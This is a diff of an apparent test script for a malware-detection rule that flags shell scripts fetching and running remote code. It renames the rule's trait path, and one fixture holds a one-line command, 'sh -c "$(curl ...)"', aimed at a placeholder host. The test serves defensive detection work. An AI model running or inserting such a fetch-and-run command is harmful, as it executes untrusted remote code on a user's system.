@@ -7,7 +7,7 @@ import subprocess
 import tempfile
 
 repo = Path(__file__).resolve().parents[2]
-trait = 'objectives/execution/payload/script-eval/network/child::shell-ip-fetch-command-substitution'
+trait = 'objectives/execution/payload/network-script-eval/child::shell-ip-fetch-command-substitution'
 cases = {
     'cooccurrence.sh': ('#!/bin/sh\n# sh -c "$(curl https://example.invalid/a)"\necho http://93.184.216.34/\n', 3),
     'no-fetch.sh': ('#!/bin/sh\necho http://93.184.216.34/\n', None),
